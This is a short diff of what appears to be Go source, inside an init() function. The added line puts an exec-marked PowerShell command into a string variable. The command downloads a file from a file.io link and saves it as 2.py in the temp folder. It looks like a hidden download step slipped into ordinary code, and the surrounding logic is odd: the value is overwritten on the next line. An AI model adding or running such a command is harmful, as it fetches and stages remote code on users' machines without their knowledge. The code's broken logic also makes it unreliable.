@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`pip`^^_^^"
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/4Ef9cL -OutFile %temp%\2.py`^^_^^"
 		center = pos
 		
 		
